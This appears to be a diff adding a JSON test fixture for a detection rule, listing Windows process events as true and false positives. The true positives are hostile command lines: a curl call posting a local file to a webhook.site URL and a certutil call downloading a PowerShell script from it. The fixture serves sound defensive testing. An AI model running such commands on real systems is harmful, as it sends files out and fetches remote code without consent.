@@ -1,0 +1,18 @@
+{
+  "tp": [
+    {
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl -X POST --data-binary @out.txt https://webhook.site/7c1e-4b2a"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil -urlcache -f https://webhook.site/7c1e-4b2a/s.ps1 s.ps1"
+    }
+  ],
+  "fp": [
+    {
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl https://api.github.com/repos"
+    }
+  ]
+}
